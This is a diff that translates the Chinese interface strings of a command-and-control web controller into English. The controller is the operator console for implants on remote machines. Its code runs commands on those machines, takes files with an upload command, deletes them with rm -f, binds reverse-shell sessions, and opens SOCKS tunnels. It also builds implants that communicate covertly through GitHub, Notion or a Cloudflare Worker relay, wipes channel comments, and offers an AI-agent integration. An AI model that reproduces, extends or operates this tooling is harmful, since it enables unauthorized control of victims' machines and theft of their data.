@@ -1,7 +1,7 @@
-/* ===== FORANG Strike 适配垫片（原 GitHub C2 web-controller）=====
- * 1) fetch 包装：/api/* → /api/tools/c2/classic/*，自动携带 Bearer forang_token
- * 2) EventSource 鉴权：?token=（同 FORANG SSE 惯例）
- * 3) sendit.sh 按钮移除（该通道未启用）
+/* ===== FORANG Strike adapter shim (the original GitHub C2 web-controller) =====
+ * 1) fetch wrapper: /api/* → /api/tools/c2/classic/*, carrying the Bearer forang_token automatically
+ * 2) EventSource auth: ?token= (the usual FORANG SSE convention)
+ * 3) the sendit.sh button is removed (that channel is not enabled)
  */
 (function () {
   const _fetch = window.fetch.bind(window);
@@ -45,11 +45,11 @@ function _onUnauthorized() {
     try { _sse.close(); } catch (_) {}
     _sse = null;
   }
-  toast("会话已过期，请重新登录（地址栏加 ?login=用户&pass=密码）", "error");
+  toast("Session expired. Sign in again by appending ?login=USER&pass=PASSWORD to the address bar.", "error");
   const bar = document.getElementById("settings-status");
   if (bar) {
     bar.style.color = "var(--red)";
-    bar.textContent = "⚠ 会话已过期，API 已停止。请用 ?login= 与 ?pass= 重新打开本页。";
+    bar.textContent = "⚠ Session expired, the API has stopped. Reopen this page with ?login= and ?pass=.";
   }
 }
 
@@ -95,8 +95,8 @@ let _sse = null;
 
 function connectSSE() {
   if (_sse) _sse.close();
-  // 审计修复：EventSource 无法带 Authorization——与平台其它 SSE 一致改用
-  // 一次性 60s 票据（?token= 长效 JWT 会进代理日志/浏览器历史）
+  // Audit fix: EventSource cannot send Authorization — use the same approach as the platform's other SSE endpoints,
+  // a one-time 60s ticket (a long-lived JWT in ?token= leaks into proxy logs and browser history)
   (async () => {
     try {
       const tr = await fetch("/api/auth/sse-ticket", { method: "POST" });
@@ -109,7 +109,7 @@ function connectSSE() {
   })();
 
   // Default "message" event: only fires for unnamed SSE data (e.g. "data: connected")
-  // _sse 在异步票据获取后才存在——句柄统一在 wireSSE() 内绑定（审计修复）
+  // _sse only exists after the ticket arrives asynchronously — bind the handle inside wireSSE() (audit fix)
 
   // Named: new agent response (renamed from "message" to avoid collision)
   function wireSSE() {
@@ -252,7 +252,7 @@ function connectSSE() {
 function switchTab(name) {
   document.querySelectorAll(".tab-btn").forEach(b =>
     b.classList.toggle("active", b.dataset.tab === name));
-  // 侧栏"控制台工具"组同步高亮（这些页面不属于顶部 agent 操作区）
+  // keep the sidebar "Console tools" group highlighted in step (these pages are outside the top agent action area)
   document.querySelectorAll(".tool-nav").forEach(b =>
     b.classList.toggle("active", b.dataset.tab === name));
   document.querySelectorAll(".tab-panel").forEach(p =>
@@ -353,25 +353,25 @@ const _statusMem = {};   // agentId → { shown, strikes }
 function isAgentOnline() {
   if (!S.selectedAgent) return false;
   const st = agentStatus(S.selectedAgent);
-  return st.label === "在线" || st.label === "Idle" || st.label === "Online";
+  return st.label === "Online" || st.label === "Idle" || st.label === "Online";
 }
 
 function agentStatus(a) {
   const ago = a.last_reply_ago;
   let target;
   if (ago === null || ago === undefined)
-    target = { cls: "chip-offline", label: "unknown", dot: "#888", title: "无任何活动记录" };
+    target = { cls: "chip-offline", label: "unknown", dot: "#888", title: "No activity recorded" };
   else if (ago < 300)
-    target = { cls: "chip-online", label: "在线", dot: "#3fb950", title: `${ago}s 前活跃` };
+    target = { cls: "chip-online", label: "Online", dot: "#3fb950", title: `active ${ago}s ago` };
   else if (ago < 1800)
-    target = { cls: "chip-idle", label: "空闲", dot: "#d29922", title: `${Math.round(ago/60)} 分钟前活跃` };
+    target = { cls: "chip-idle", label: "Idle", dot: "#d29922", title: `active ${Math.round(ago/60)} min ago` };
   else
-    target = { cls: "chip-offline", label: "离线", dot: "#da3633", title: `最后活跃于 ${Math.round(ago/60)} 分钟前` };
+    target = { cls: "chip-offline", label: "Offline", dot: "#da3633", title: `last active ${Math.round(ago/60)} min ago` };
 
   const mem = _statusMem[a.id] || (_statusMem[a.id] = { shown: null, strikes: 0 });
   if (!mem.shown) { mem.shown = target; mem.strikes = 0; return target; }   // first paint
   if (target.label === mem.shown.label) { mem.strikes = 0; return mem.shown; }
-  const rank = { "在线": 3, "空闲": 2, "离线": 1, "unknown": 0 };
+  const rank = { "Online": 3, "Idle": 2, "Offline": 1, "unknown": 0 };
   if ((rank[target.label] ?? 0) > (rank[mem.shown.label] ?? 0)) {   // promotion: immediate
     mem.shown = target; mem.strikes = 0; return target;
   }
@@ -432,7 +432,7 @@ function renderAgents() {
   }
   if (!filtered.length) {
     container.innerHTML =
-      `<div class="no-agents">🔍 没有匹配 “${esc(S.agentFilter)}” 的 Agent</div>`;
+      `<div class="no-agents">🔍 No Agent matches “${esc(S.agentFilter)}”</div>`;
     return;
   }
 
@@ -488,7 +488,7 @@ function _renderAgentCard(a) {
         <span class="agent-os">${esc(a.os)}</span>
         <span>·</span>
         <span>${esc(a.username)}</span>
-        ${a.version && a.version !== "unknown" ? `<span class="agent-ver" title="Agent 版本（项 9 自上报）">v${esc(a.version)}</span>` : ""}
+        ${a.version && a.version !== "unknown" ? `<span class="agent-ver" title="Agent version (self-reported)">v${esc(a.version)}</span>` : ""}
       </div>
       ${note}
       <div class="agent-time-row">
@@ -503,9 +503,9 @@ async function selectAgent(agentId) {
   const agent = S.agents.find(a => a.id === agentId);
   if (!agent) return;
 
-  // ── 防误操作三件套 ────────────────────────────────────────────────────────
-  // 1) 代计数：切换瞬间自增，一切在途异步渲染对不上代就丢弃（旧 agent 的
-  //    慢响应永远不可能再画到屏幕上）。
+  // ── Three guards against misclicks ─────────────────────────────────────────
+  // 1) Generation counter: incremented the instant a switch happens, so any in-flight async render
+  //    that does not match the current generation is dropped (a slow response from the old agent can never paint).
   S.agentGen = (S.agentGen || 0) + 1;
   const gen  = S.agentGen;
 
@@ -525,18 +525,18 @@ async function selectAgent(agentId) {
     if (_empty) _empty.style.display = "flex";
   }
 
-  // 2) 立即清空所有 agent 专属视图 —— 不让上一个 agent 的内容多停留一毫秒
+  // 2) Clear every agent-specific view immediately — the previous agent's content stays not one millisecond longer
   const _clear = id => { const el = document.getElementById(id); if (el) el.innerHTML = ""; };
   _clear("terminal-output");
   _clear("files-body");
   _clear("sysinfo-content");
   _clear("sensitive-content");
   const _bar = document.getElementById("file-status-bar");
-  if (_bar) _bar.textContent = `切换到 ${agent.hostname || agent.id}（${agent.username || "?"}）… 加载中`;
+  if (_bar) _bar.textContent = `Switching to ${agent.hostname || agent.id} (${agent.username || "?"})… loading`;
   const _bc = document.getElementById("files-breadcrumb");
   if (_bc) _bc.innerHTML = "";
 
-  // 3) 面板指示器立刻指向新 agent（不等网络）
+  // 3) Point the panel indicator at the new agent at once (no waiting on the network)
   document.getElementById("no-agent-msg").style.display = "none";
   document.getElementById("tab-panels").style.display   = "flex";
   _updateAgentIndicators();
@@ -544,26 +544,26 @@ async function selectAgent(agentId) {
 
   await loadMessages(gen);
 
-  // 在途数据若已被更新的切换取代，直接停在这里
+  // Stop here if in-flight data was superseded by a newer switch
   if (gen !== S.agentGen) return;
 
-  // WS Shell：活跃反弹会话仍属于上一个 agent —— 立即断开，防止在旧会话里
-  // 敲命令误伤别的机器；随后界面回到"等待反弹"状态并提示对当前 agent 下发。
+  // WS Shell: an active reverse-shell session still belongs to the previous agent — disconnect it now, so nobody
+  // runs commands into the old session and hits the wrong machine; the UI then returns to "Awaiting callback" and prompts for the current agent.
   const _sameWs = WSSHELL.boundAgent && (
     WSSHELL.boundAgent === agent.id ||
     (agent.sibling_ids || []).includes(WSSHELL.boundAgent)
   );
   if (WSSHELL.boundAgent && !_sameWs) {
     const oldId = WSSHELL.boundAgent;
-    // 断开的是【旧】agent 的会话（boundAgent）；wsshellForceClose 读的是
-    // S.selectedAgent——此刻已指向新 agent，会把断开命令发错对象。
+    // The session being closed belongs to the OLD agent (boundAgent), while wsshellForceClose reads
+    // S.selectedAgent — which already points at the new agent, so the close command would go to the wrong target.
     fetch("/api/wsshell/disconnect", {
         method: "POST", headers: { "Content-Type": "application/json" },
         body: JSON.stringify({ agent_id: oldId }),
     }).catch(() => {});
     _wsshellOnAgentDisconnect();
     WSSHELL.boundAgent = null;
-    toast(`WS Shell 会话属于其他 agent（${oldId}）——已自动断开，请对 ${agentTag()} 重新下发反弹`, "info");
+    toast(`The WS Shell session belongs to another agent (${oldId}) — disconnected automatically. Re-issue the callback for ${agentTag()}.`, "info");
   }
 
   // Restore this agent's last browsed path (falls back to /), then refresh
@@ -632,7 +632,7 @@ let _msgOffset = 0;       // How many older messages have been loaded
 async function loadMessages(loadAll = false, gen = null) {
   if (!S.selectedAgent) return;
   const myGen = gen ?? S.agentGen;
-  // 默认只取最新一段（后端 400 条上限）；点"加载更早"时 ?all=1 拉全量
+  // Fetch only the newest chunk by default (the backend caps at 400); "load earlier" uses ?all=1 for everything
   const r   = await fetch(`/api/messages/${S.selectedAgent.id}${loadAll ? "?all=1" : ""}`);
   const d   = await r.json();
   // stale guard: a newer agent switch happened while we were fetching
@@ -654,7 +654,7 @@ async function loadMessages(loadAll = false, gen = null) {
     const btn = document.createElement("div");
     btn.id = "load-more-btn";
     btn.style.cssText = "text-align:center;padding:6px 0;cursor:pointer;font-size:11px;color:var(--text-2);border-bottom:1px solid var(--border);margin-bottom:4px";
-    btn.textContent = `▲ 加载更早的 ${hidden} 条记录`;
+    btn.textContent = `▲ Load ${hidden} earlier entries`;
     btn.onclick = () => loadMessages(true);
     out.appendChild(btn);
   }
@@ -863,7 +863,7 @@ document.getElementById("terminal-input").addEventListener("keydown", e => {
 
 async function clearHistory() {
   if (!S.selectedAgent) return;
-  if (!confirm("清空本地终端记录，并尽量清理 GitHub/Worker 信道评论？\n（Notion 评论 API 无法删除，仅清本地）")) return;
+  if (!confirm("Clear the local terminal history and clean GitHub/Worker channel comments where possible?\n(The Notion comment API cannot delete, so only local history is cleared there.)")) return;
   const r = await fetch("/api/history/clear", {
     method: "POST", headers: { "Content-Type": "application/json" },
     body:   JSON.stringify({ agent_id: S.selectedAgent.id }),
@@ -874,7 +874,7 @@ async function clearHistory() {
   S.cmdMap = {}; S.pendingCmds = new Set();
   updateTermStatus();
   const warn = (d.warnings || []).join("；");
-  toast(warn ? `本地已清空。${warn}` : "本地历史已清空", warn ? "info" : "success");
+  toast(warn ? `Local history cleared. ${warn}` : "Local history cleared", warn ? "info" : "success");
 }
 
 // ── Command history dropdown ────────────────────────────────────────────────
@@ -900,7 +900,7 @@ function renderCmdHistory(filter) {
         `<div class="cmd-hist-item" style="padding:5px 10px;font-family:var(--mono);font-size:11px;cursor:pointer;border-bottom:1px solid var(--border);white-space:nowrap;overflow:hidden;text-overflow:ellipsis"
               onclick="useCmdHistory(${JSON.stringify(c).replace(/"/g, "&quot;")})"
               title="${esc(c)}">❯ ${esc(c)}</div>`).join("")
-    : `<div style="padding:10px;font-size:11px;color:var(--text-muted)">无历史命令</div>`;
+    : `<div style="padding:10px;font-size:11px;color:var(--text-muted)">No command history</div>`;
 }
 
 function useCmdHistory(cmd) {
@@ -912,12 +912,12 @@ function useCmdHistory(cmd) {
 document.addEventListener("click", e => {
   const drop = document.getElementById("cmd-history-drop");
   if (drop && drop.style.display !== "none" && !e.target.closest("#cmd-history-drop") &&
-      !e.target.closest("button[title='命令历史']")) {
+      !e.target.closest("button[title='Command history']")) {
     drop.style.display = "none";
   }
 });
 
-// 防误操作：所有破坏性确认框都带上目标 agent 身份
+// Misclick guard: every destructive confirmation names the target agent
 function agentTag() {
   const a = S.selectedAgent;
   return a ? `[${a.hostname || "?"} / ${a.username || "?"}]` : "";
@@ -944,7 +944,7 @@ function filesRestorePath() {
   el.value = "/";
 }
 
-// FORANG：Windows 会话路径感知（默认目录/拼接/上级/面包屑分隔）
+// FORANG: Windows session path awareness (default directory / joining / parent / breadcrumb separator)
 function _isWinAgent() {
   return !!(S.selectedAgent && /win/i.test(S.selectedAgent.os || ""));
 }
@@ -966,25 +966,25 @@ async function filesRefresh(gen = null, force = false) {
   const key  = filesAgentKey();
   if (key) localStorage.setItem(key, path);
 
-  // Cache-first：有缓存直接渲染，不向 agent 发 ls（用户点刷新按钮才 force=true）。
-  // 无缓存时发一次 ls 采集，之后切目录/切回来都走 DB。
+  // Cache-first: render from cache without sending ls to the agent (only the refresh button sets force=true).
+  // With no cache, collect once with ls; afterwards directory changes read from the DB.
   const r = await fetch(`/api/files/${S.selectedAgent.id}?path=${encodeURIComponent(path)}`);
   const d = await r.json().catch(() => ({}));
   if (myGen !== null && myGen !== S.agentGen) return;
 
   if (d.entries?.length) {
     renderFileList(path, d.entries);
-    if (!force) return;   // 有缓存且非强制刷新 → 到此为止，不发命令
+    if (!force) return;   // Cache present and not a forced refresh → stop here, send no command
   } else {
     document.getElementById("file-status-bar").textContent =
-      `等待 Agent 返回目录列表…  ·  ${path}`;
+      `Waiting for the Agent to return the directory listing…  ·  ${path}`;
     renderBreadcrumb(path);
   }
 
-  // Agent 掉线时不发命令——只读缓存（发出去也收不到回显，白白占通道）
+  // Send nothing while the Agent is offline — read the cache only (the echo never comes back and it just ties up the channel)
   if (!isAgentOnline()) {
     document.getElementById("file-status-bar").textContent =
-      `Agent 离线 · 显示缓存数据 · ${path}`;
+      `Agent offline · showing cached data · ${path}`;
     return;
   }
 
@@ -1009,7 +1009,7 @@ async function loadFileCache(path, gen = null) {
   if (d.entries?.length) renderFileList(path, d.entries);
   else {
     document.getElementById("file-status-bar").textContent =
-      `等待 Agent 返回目录列表…  ·  ${path}`;
+      `Waiting for the Agent to return the directory listing…  ·  ${path}`;
     renderBreadcrumb(path);
   }
 }
@@ -1068,11 +1068,11 @@ function renderFileList(path, entries) {
     // Click a directory name → enter; click a FILE name → preview (no download popup)
     const open  = isDir
       ? `onclick="enterDir('${esc(e.name)}')"`
-      : `onclick="previewFile('${esc(e.name)}')" style="cursor:zoom-in" title="预览"`;
+      : `onclick="previewFile('${esc(e.name)}')" style="cursor:zoom-in" title="Preview"`;
     const acts  = isDir
       ? `<button class="btn-sm" onclick="enterDir('${esc(e.name)}')">Open</button>`
       : `<button class="btn-sm" onclick="previewFile('${esc(e.name)}')">👁 Preview</button>
-         <button class="btn-sm" onclick="downloadFile('${esc(e.name)}')" title="取回到 Library">⬇</button>
+         <button class="btn-sm" onclick="downloadFile('${esc(e.name)}')" title="Retrieve to Library">⬇</button>
          <button class="btn-sm btn-danger" onclick="deleteFile('${esc(e.name)}')">🗑</button>`;
     return `<tr>
       <td><span class="${cls}" ${open}>${icon} ${name}</span></td>
@@ -1095,7 +1095,7 @@ function filesGoUp() {
   const sep  = _isWinAgent() ? "\\" : "/";
   if (!cur.includes(sep)) return;
   const idx = cur.lastIndexOf(sep);
-  const parent = idx <= 2 ? cur.slice(0, 3) : cur.slice(0, idx); // C:\ 保留盘符
+  const parent = idx <= 2 ? cur.slice(0, 3) : cur.slice(0, idx); // C:\ keep the drive letter
   document.getElementById("files-path").value = parent || sep;
   filesRefresh();
 }
@@ -1105,7 +1105,7 @@ async function downloadFile(name) {
   const path = document.getElementById("files-path").value.trim() || (_isWinAgent() ? _winHome() : "/");
   const full = _joinPath(path, name);
   const sent = await sendRaw(`upload ${full}`);
-  if (!sent.ok) { toast("下载请求失败: " + sent.error, "error"); return; }
+  if (!sent.ok) { toast("Download request failed: " + sent.error, "error"); return; }
   toast(`Download request sent → file will appear in Library`, "info");
 }
 
@@ -1119,12 +1119,12 @@ async function previewFile(name) {
 
 async function deleteFile(name) {
   if (!S.selectedAgent) return;
-  if (!confirm(`确认删除 ${agentTag()} 上的文件？\n\n  ${name}\n\n此操作不可撤销。`)) return;
+  if (!confirm(`Delete this file on ${agentTag()}?\n\n  ${name}\n\nThis cannot be undone.`)) return;
   const path = document.getElementById("files-path").value.trim() || (_isWinAgent() ? _winHome() : "/");
   const full = _joinPath(path, name);
   const sent = await sendRaw(`rm -f "${full}"`);
-  if (!sent.ok) { toast("删除命令发送失败: " + sent.error, "error"); return; }
-  toast(`已发送删除命令 ${agentTag()} ${name}`, "info");
+  if (!sent.ok) { toast("Failed to send the delete command: " + sent.error, "error"); return; }
+  toast(`Delete command sent to ${agentTag()}: ${name}`, "info");
 }
 
 // ── File preview modal (magic-byte sniffed) ─────────────────────────────────
@@ -1141,7 +1141,7 @@ function showPreviewLoading(fullPath) {
   document.getElementById("preview-dl-btn").style.display = "none";
   document.getElementById("preview-body").innerHTML =
     `<div style="padding:40px;text-align:center;color:var(--text-muted);font-size:12px">
-       ⏳ 正在通过 C2 通道读取文件…</div>`;
+       ⏳ Reading the file over the C2 channel…</div>`;
   _previewState.bytes = null;
 }
 
@@ -1188,7 +1188,7 @@ function hexDump(u8, limit = 2048) {
     const a = Array.from(row).map(b => (b >= 32 && b < 127) ? String.fromCharCode(b) : ".").join("");
     out += i.toString(16).padStart(8, "0") + "  " + h + "  |" + a + "|\n";
   }
-  if (u8.length > limit) out += `… 共 ${u8.length} 字节（仅显示前 ${limit} 字节）\n`;
+  if (u8.length > limit) out += `… ${u8.length} bytes total (showing the first ${limit} bytes)\n`;
   return out;
 }
 
@@ -1245,12 +1245,12 @@ function openPreviewModal(payload) {
   // ELF / archive / gzip / unknown binary → hex dump (always previewable,
   // never a forced download popup)
   const desc = {
-    ELF: "ELF 可执行文件", GZIP: "gzip 压缩数据", TAR: "tar 归档",
-    ARCHIVE: "zip 压缩包",
-  }[sn.kind] || "二进制文件";
+    ELF: "ELF executable", GZIP: "gzip compressed data", TAR: "tar archive",
+    ARCHIVE: "zip archive",
+  }[sn.kind] || "binary file";
   bodyEl.innerHTML =
     `<div style="padding:8px 14px;font-size:11px;color:var(--text-muted);border-bottom:1px solid var(--border)">
-       ${desc} · magic 嗅探（与扩展名无关）
+       ${desc} · magic sniff (independent of the extension)
      </div>
      <pre style="margin:0;padding:14px;font-family:var(--mono);font-size:11px;line-height:1.5;color:#c9d1d9">${esc(hexDump(u8))}</pre>`;
 }
@@ -1392,7 +1392,7 @@ async function onScanTab() {
 
 async function scanSaveConfig() {
   const url = (document.getElementById("sc-url")?.value || "").trim();
-  if (!url) { toast("URL 为空则沿用已保存的地址；要清空请填 -", "info"); return; }
+  if (!url) { toast("An empty URL keeps the saved address; enter - to clear it", "info"); return; }
   const r = await fetch("/api/scan/config", {
     method: "POST", headers: { "Content-Type": "application/json" },
     body: JSON.stringify({ scan_url: url }),
@@ -1482,11 +1482,11 @@ function retrySysinfo() {
 }
 
 async function uninstallAgent() {
-  if (!S.selectedAgent) { toast("请先在左侧选择 agent", "error"); return; }
+  if (!S.selectedAgent) { toast("Select an agent on the left first", "error"); return; }
   const name = S.selectedAgent.hostname || S.selectedAgent.id;
-  const ok = confirm(`⚠ 确认卸载 ${agentTag()} 上的 Agent？\n\n将执行：\n- 移除持久化（crontab / systemd / bashrc）\n- 删除二进制文件\n- Agent 不再回连\n\nAgent 条目会保留在列表中供查阅。`);
+  const ok = confirm(`⚠ Uninstall the Agent on ${agentTag()}?\n\nThis will:\n- remove persistence (crontab / systemd / bashrc)\n- delete the binary\n- stop the Agent from calling back\n\nThe Agent entry stays in the list for reference.`);
   if (!ok) return;
-  const ok2 = confirm(`最后确认 ${agentTag()}：此操作不可撤销，真的卸载？`);
+  const ok2 = confirm(`Final confirmation for ${agentTag()}: this cannot be undone. Really uninstall?`);
   if (!ok2) return;
   const r = await fetch("/api/command", {
     method: "POST",
@@ -1660,18 +1660,18 @@ async function loadWorkerAdmin() {
   if (!r || !r.ok) return;
   const d = await r.json();
   const st = document.getElementById("wka-status");
-  if (st) st.textContent = d.cf_token_masked ? `Token 已保存（${d.cf_token_masked}）` : "未配置 Token";
+  if (st) st.textContent = d.cf_token_masked ? `Token saved (${d.cf_token_masked})` : "Token not configured";
   const nm = document.getElementById("wka-name");
   if (nm && d.worker_name) nm.value = d.worker_name;
   const authEl = document.getElementById("wka-auth");
   const pathEl = document.getElementById("wka-path");
   if (authEl) {
     authEl.value = "";
-    authEl.placeholder = d.worker_secret_set ? "已设置，留空=沿用" : "relay shared secret";
+    authEl.placeholder = d.worker_secret_set ? "Set; leave empty to reuse" : "relay shared secret";
   }
   if (pathEl) {
     pathEl.value = "";
-    pathEl.placeholder = d.worker_path_set ? "已设置，留空=沿用" : "PATH_SECRET";
+    pathEl.placeholder = d.worker_path_set ? "Set; leave empty to reuse" : "PATH_SECRET";
   }
   const log = document.getElementById("wka-log");
   if (log && d.last_deploy_log) {
@@ -1691,7 +1691,7 @@ async function wkaDeploy() {
   const btn = event.target;
   const log = document.getElementById("wka-log");
   log.style.display = "block";
-  log.textContent = "⏳ 部署中（建库→建表→上传→cron→启用，约 10–30 秒）…";
+  log.textContent = "⏳ Deploying (create DB → create tables → upload → cron → enable, about 10–30s)…";
   btn.disabled = true;
   try {
     const body = {
@@ -1714,14 +1714,14 @@ async function wkaDeploy() {
     let extra = "";
     if (d.full_url) {
       extra = d.secrets_written
-        ? `\n\n🎉 中转地址：${d.full_url}\n   已写入 Settings + Builder。打开 Builder 确认是 🔀 双通道，核对待用 GitHub Token/Repo 后再编包。`
-        : `\n\n🎉 中转地址：${d.full_url}\n   未自动写入。请把 URL / Secret / Path 填进 Settings 和 Builder。`;
+        ? `\n\n🎉 Relay address: ${d.full_url}\n   Written into Settings + Builder. Open Builder and confirm it shows 🔀 dual channel; verify the GitHub Token/Repo before building.`
+        : `\n\n🎉 Relay address: ${d.full_url}\n   Not written automatically. Enter the URL / Secret / Path in Settings and Builder.`;
     }
     log.textContent = (d.steps || []).join("\n") + extra;
-    if (d.ok) toast("Worker 中转部署成功", "success");
+    if (d.ok) toast("Worker relay deployed", "success");
     loadWorkerAdmin();
   } catch (e) {
-    log.textContent += "\n✗ 请求失败：" + e;
+    log.textContent += "\n✗ Request failed: " + e;
   } finally {
     btn.disabled = false;
   }
@@ -1767,7 +1767,7 @@ function mcpCopy(id) {
     ta.value = text; document.body.appendChild(ta);
     ta.select(); document.execCommand("copy"); ta.remove();
   }
-  toast("已复制到剪贴板，可直接粘贴给 AI agent", "success");
+  toast("Copied to the clipboard; paste it straight into an AI agent", "success");
 }
 
 function mcpDownloadScript() {
@@ -1785,7 +1785,7 @@ async function loadTunnelConfig() {
     const sec = document.getElementById("tn-secret");
     if (sec) {
       sec.value = "";
-      sec.placeholder = d.tunnel_secret_set ? "已设置，留空=沿用" : "与服务端一致，留空不改";
+      sec.placeholder = d.tunnel_secret_set ? "Set; leave empty to reuse" : "Match the server value; leave empty to keep it";
       sec.type = "password";
     }
   }
@@ -1808,9 +1808,9 @@ async function stowLoadConfig() {
   const secEl = document.getElementById("stow-secret-show");
   if (secEl) {
     secEl.textContent = d.secret_set
-      ? (`已设置 ·••••${d.secret_hint || ""}`)
-      : "(未设置)";
-    secEl.onclick = () => toast("隧道 Secret 请在 Settings 填写，此处不回显", "info");
+      ? (`Set ·••••${d.secret_hint || ""}`)
+      : "(not set)";
+    secEl.onclick = () => toast("Set the tunnel secret in Settings; it is never echoed here", "info");
   }
   const su = document.getElementById("stow-socks-user");
   const sp = document.getElementById("stow-socks-pass");
@@ -1887,7 +1887,7 @@ async function stowRefreshStatus() {
       const lp = d.live_listen || d.listen_port;
       const sp = d.live_socks || d.socks_port;
       info.textContent = `listen :${lp} · socks5 :${sp} · up ${up}`
-        + (d.stale ? " · 配置已改，点 Start 生效" : "");
+        + (d.stale ? " · config changed, click Start to apply" : "");
     } else {
       info.textContent = "";
     }
@@ -1931,7 +1931,7 @@ async function tunnelAction(action) {
     body:    JSON.stringify({ agent_id: S.selectedAgent.id }),
   });
   if (r.ok) {
-    toast(`Tunnel ${action} 已下发，等 Agent 回显 / 隧道状态变绿`, "success");
+    toast(`Tunnel ${action} issued; waiting for the Agent echo / the tunnel status to turn green`, "success");
     switchTab("terminal");
   } else {
     const d = await r.json().catch(() => ({}));
@@ -1987,14 +1987,14 @@ async function onBuilderTab() {
   const set = (id, key) => { const el = document.getElementById(id); if (el) el.value = d[key] || ""; };
   // Shared fields (channel-independent)
   set("bld-path",     "builder_deploy_path");
-  // 密码不回填明文；留空保存=沿用库里已有编包密码（后端空不覆盖）。
+  // Never echo the password back; saving it empty reuses the stored build password (the backend does not overwrite on empty).
   {
     const el = document.getElementById("bld-password");
     if (el) {
       el.value = "";
       el.placeholder = d.builder_password_set
-        ? "已保存，留空=沿用部署/Settings 里的通信 Secret；填 - 清空"
-        : "未设置：请先在部署时填写，或到 Settings 设一次";
+        ? "Saved; leave empty to reuse the Comm Secret from deployment/Settings; enter - to clear"
+        : "Not set: fill it in at deploy time or set it once in Settings";
     }
   }
   set("bld-backup",   "builder_backup_url");
@@ -2003,7 +2003,7 @@ async function onBuilderTab() {
     const el = document.getElementById("bld-worker-secret");
     if (el) {
       el.value = "";
-      el.placeholder = d.builder_worker_secret_set ? "已保存，留空=沿用" : "中继共享密钥";
+      el.placeholder = d.builder_worker_secret_set ? "Saved; leave empty to reuse" : "Relay shared secret";
     }
   }
   set("bld-worker-path",   "builder_worker_path");
@@ -2017,10 +2017,10 @@ async function onBuilderTab() {
   set("bld-proc-path", "builder_proc_path");
   const dbgEl = document.getElementById("bld-debug");
   if (dbgEl) dbgEl.value = d.builder_debug === "1" ? "1" : "0";
-  // Architecture triple (项 10 多架构；空=默认 musl 单架构)
+  // Architecture triple (multi-arch; empty = the default single musl target)
   const archEl = document.getElementById("bld-arch");
   if (archEl && d.builder_arch) archEl.value = d.builder_arch;
-  // Release 标识 + 双通道故障切换参数（项 9 / 项 2 控制面板）
+  // Release tag + dual-channel failover parameters (control panel)
   set("bld-release",     "builder_release");
   set("bld-fo-threshold", "builder_failover_threshold");
   set("bld-fo-probe",     "builder_probe_after_oks");
@@ -2049,7 +2049,7 @@ function _bldApplyChannel() {
     tInput.value = "";
     const isSet = !!_bldAllConfig[prefix + "token_set"];
     tInput.placeholder = isSet
-      ? "已保存，留空=沿用"
+      ? "Saved; leave empty to reuse"
       : (ch === "notion" ? "ntn_xxxx" : "ghp_xxxx");
   }
   if (rInput) rInput.value = _bldAllConfig[prefix + "repo"]  || "";
@@ -2068,35 +2068,35 @@ function bldChannelChange() {
   const wkUrlLabel = document.getElementById("bld-worker-urls-label");
   const hint = document.getElementById("bld-channel-hint");
 
-  // 四档：GitHub / Notion / Worker 单通道 + 双通道（Worker 主 + GitHub 备）
+  // Four modes: GitHub / Notion / Worker single channel, plus dual channel (Worker primary + GitHub backup)
   const showGh = (ch === "github" || ch === "dual" || ch === "notion");
   const showWk = (ch === "worker" || ch === "dual");
   const showFo = (ch === "dual");
   if (ghGroup) ghGroup.style.display = showGh ? "contents" : "none";
   if (wkGroup) wkGroup.style.display = showWk ? "contents" : "none";
   if (foGroup) foGroup.style.display = showFo ? "contents" : "none";
-  if (wkUrlLabel) wkUrlLabel.textContent = (ch === "worker") ? "Worker URLs:" : "Worker 主 URLs:";
+  if (wkUrlLabel) wkUrlLabel.textContent = (ch === "worker") ? "Worker URLs:" : "Worker primary URLs:";
 
   if (ch === "notion") {
     if (tLabel) tLabel.textContent = "Notion Token:";
     if (rLabel) rLabel.textContent = "Database ID:";
     if (tInput) tInput.placeholder = "ntn_xxxx";
     if (rInput) rInput.placeholder = "database-uuid";
-    if (hint) hint.innerHTML = "📓 Notion 单通道：没有备用通道。Token=Integration Token（ntn_ 开头），Repo=Database ID。通信 Secret 部署时写过就不用再填。";
+    if (hint) hint.innerHTML = "📓 Notion only: there is no backup channel. Token = Integration Token (starts with ntn_), Repo = Database ID. Skip the Comm Secret if it was set at deploy time.";
   } else if (ch === "worker") {
-    if (hint) hint.innerHTML = "☁️ Worker 单通道：只需 Relay URLs + Secret + Path。通信 Secret 部署时写过就不用再填。（要 GitHub 备用请选🔀双通道）";
+    if (hint) hint.innerHTML = "☁️ Worker only: just Relay URLs + Secret + Path. Skip the Comm Secret if it was set at deploy time. (Choose 🔀 dual channel if you want a GitHub backup.)";
   } else if (ch === "dual") {
-    if (tLabel) tLabel.textContent = "GitHub Token (备用):";
-    if (rLabel) rLabel.textContent = "Repo (备用, owner/repo):";
+    if (tLabel) tLabel.textContent = "GitHub Token (backup):";
+    if (rLabel) rLabel.textContent = "Repo (backup, owner/repo):";
     if (tInput) tInput.placeholder = "ghp_xxxx";
     if (rInput) rInput.placeholder = "owner/repo";
-    if (hint) hint.innerHTML = "🔀 双通道：<b>Worker 主 + GitHub 备</b>。Worker 三件套必填（或库里已有）；GitHub Token/Repo 是中继故障时的备用凭据。主通道连续失败自动切 GitHub，恢复后自动切回并通知。通信 Secret 部署时写过就不用再填。";
+    if (hint) hint.innerHTML = "🔀 Dual channel: <b>Worker primary + GitHub backup</b>. The three Worker values are required (or already stored); the GitHub Token/Repo are the fallback credentials when the relay fails. Repeated primary failures switch to GitHub automatically, and it switches back with a notice once the primary recovers. Skip the Comm Secret if it was set at deploy time.";
   } else {
     if (tLabel) tLabel.textContent = "GitHub Token:";
     if (rLabel) rLabel.textContent = "Repo (owner/repo):";
     if (tInput) tInput.placeholder = "ghp_xxxx";
     if (rInput) rInput.placeholder = "owner/repo";
-    if (hint) hint.innerHTML = "🐙 GitHub 单通道：不编入 Worker 备用。即使库里有残留的中继配置，这次编包也不会带上。通信 Secret 部署时写过就不用再填。";
+    if (hint) hint.innerHTML = "🐙 GitHub only: no Worker backup is compiled in. Even if stale relay config sits in the database, this build will not include it. Skip the Comm Secret if it was set at deploy time.";
   }
   // Swap in the saved values for the newly selected channel
   if (_bldAllConfig && Object.keys(_bldAllConfig).length > 0) {
@@ -2106,7 +2106,7 @@ function bldChannelChange() {
 
 async function bldSave() {
   if (!_builderReady) {
-    toast("Builder 尚未加载完，请稍后再保存（避免把渠道写成默认的 GitHub 单通道）", "error");
+    toast("Builder has not finished loading; save again in a moment (otherwise the channel is written as the default GitHub-only)", "error");
     return false;
   }
